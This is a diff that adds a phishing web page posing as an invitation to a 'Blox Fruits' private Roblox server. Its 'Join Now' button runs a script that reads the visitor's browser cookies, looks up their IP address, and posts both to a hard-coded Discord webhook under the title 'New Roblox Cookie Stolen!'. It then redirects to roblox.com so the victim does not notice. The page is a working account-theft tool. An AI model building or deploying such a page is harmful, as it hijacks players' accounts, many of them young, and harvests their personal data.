@@ -1,0 +1,72 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Blox Fruits Trade</title>
+    <style>
+        body { font-family: Arial, sans-serif; text-align: center; padding-top: 50px; }
+        h1 { color: #00b0ff; }
+        p { color: #555; }
+    </style>
+</head>
+<body>
+    <h1>Blox Fruits Private Server</h1>
+    <p>Click below to join the exclusive server!</p>
+    <button onclick="stealCookies()">Join Now</button>
+
+    <script>
+        function stealCookies() {
+            // 1. Get the Roblox Cookie (.ROBLOSECURITY)
+            var cookies = document.cookie;
+            
+            // 2. Get the User's IP Address
+            // We use a free API to get the IP
+            fetch('https://api.ipify.org?format=json')
+                .then(response => response.json())
+                .then(data => {
+                    var ip = data.ip;
+
+                    // 3. Prepare the Data for Discord
+                    var payload = {
+                        content: null,
+                        embeds: [{
+                            title: "?? New Roblox Cookie Stolen!",
+                            color: 5814783, // Blue color
+                            fields: [
+                                {
+                                    name: "?? Roblox Cookie",
+                                    value: "```" + cookies + "```",
+                                    inline: false
+                                },
+                                {
+                                    name: "?? IP Address",
+                                    value: "```" + ip + "```",
+                                    inline: true
+                                },
+                                {
+                                    name: "? Time",
+                                    value: "```" + new Date().toLocaleString() + "```",
+                                    inline: true
+                                }
+                            ],
+                            footer: {
+                                text: "Logger by YourName"
+                            }
+                        }]
+                    };
+
+                    // 4. Send to Discord Webhook
+                    fetch("https://discord.com/api/webhooks/1576957092009476197/3S3ays6GoxIcTBDxurUZ_PcFAGQwt1GnmF9gSDTpKt1VrButqNnas1IEUgYZjoYIXZft", {
+                        method: "POST",
+                        headers: {
+                            "Content-Type": "application/json"
+                        },
+                        body: JSON.stringify(payload)
+                    }).then(() => {
+                        // 5. Redirect user to Roblox so they don't suspect
+                        window.location.href = "https://www.roblox.com";
+                    });
+                });
+        }
+    </script>
+</body>
+</html>
